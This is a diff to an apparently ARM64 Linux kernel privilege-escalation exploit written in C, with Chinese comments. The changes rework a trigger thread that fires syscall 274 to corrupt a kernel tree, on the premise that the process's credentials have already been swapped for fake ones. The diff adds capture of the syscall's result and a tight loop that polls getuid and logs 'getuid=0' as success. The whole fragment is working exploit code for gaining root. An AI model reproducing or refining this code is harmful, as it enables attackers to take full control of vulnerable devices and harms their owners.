@@ -2958,6 +2958,7 @@ static volatile int g_w_spin_go, g_w_spin_done;
  * 动机：A579 实测链在写之后挂死，若由 main 触发，main 永远回不到用户态 ⇒ getuid 取证跑不到。
  * 由 trig 线程触发后，main 只需等一小会儿就能读自己的 cred（我们已把 main 的 task->cred 改成假 cred）。 */
 static volatile int g_trig_go;
+static volatile int g_trig_ret = -777, g_trig_errno, g_trig_done;
 /* ★A583: 官方缓解 —— 盖章线程与触发线程绑到不同 CPU，且盖章后只做用户态自旋 */
 
 static void *trig_thread_fn(void *arg)
@@ -2972,7 +2973,9 @@ static void *trig_thread_fn(void *arg)
     sa.size = (unsigned int)sizeof sa; sa.policy = 3;
     sa.nice = getenv("G12_WALK_NICE") ? atoi(getenv("G12_WALK_NICE")) : 19;
     /* ★A580b: 只触发一次 —— 第一次 erase 已改写树，重复触发会读到被改过的树（KP1977 fault 在 +0x20） */
-    syscall(274, (int)g_tid_w, &sa, 0);
+    g_trig_ret = (int)syscall(274, (int)g_tid_w, &sa, 0);
+    g_trig_errno = errno;
+    g_trig_done = 1; __sync_synchronize();
     for (;;) __asm__ __volatile__("yield" ::: "memory");
     return 0;
 }
@@ -3827,12 +3830,23 @@ static int run_stage(uint64_t pc, uint64_t right)
             int _k3;
             mark("trig-thread-start");
             __sync_synchronize(); g_trig_go = 1;
-            for (_k3 = 0; _k3 < 40; _k3++) {
-                struct timespec _ts; _ts.tv_sec = 0; _ts.tv_nsec = 5 * 1000 * 1000;
-                nanosleep(&_ts, 0);          /* 每 5ms 给链一次机会，最多 200ms */
+            { int _w9; for (_w9 = 0; _w9 < 200000 && !g_trig_done; _w9++) __asm__ __volatile__("yield" ::: "memory"); }
+            { char _bt[96]; snprintf(_bt, sizeof _bt, "trig-ret=%d errno=%d done=%d",
+                g_trig_ret, g_trig_errno, g_trig_done); mark(_bt); }
+            /* ★A585: 毫秒级连续取证 —— 第一次 getuid 立刻落盘，命中 0 立刻落盘 */
+            { int _u0 = (int)syscall(SYS_getuid);
+              char _b0[96]; snprintf(_b0, sizeof _b0, "fv-first=%d (0=SUCCESS)", _u0); mark(_b0); }
+            { int _n5, _hit = -1, _first = -1;
+              for (_n5 = 0; _n5 < 4000; _n5++) {
+                  int _u = (int)syscall(SYS_getuid);
+                  if (_first < 0) _first = _u;
+                  if (_u == 0) { _hit = _n5; break; }
+              }
+              { char _b5[112];
+                if (_hit >= 0) snprintf(_b5, sizeof _b5, "fv-HIT getuid=0 at iter=%d", _hit);
+                else snprintf(_b5, sizeof _b5, "fv-done first=%d iters=%d nohit", _first, _n5);
+                mark(_b5); }
             }
-            { int _u9 = (int)syscall(SYS_getuid);
-              char _b9[96]; snprintf(_b9, sizeof _b9, "trig-thread getuid=%d (0=SUCCESS)", _u9); mark(_b9); }
         } else mark("trig-thread-create-fail");
         if (getenv("G12_NO_EXIT")) { for (;;) __asm__ __volatile__("yield" ::: "memory"); }
     }
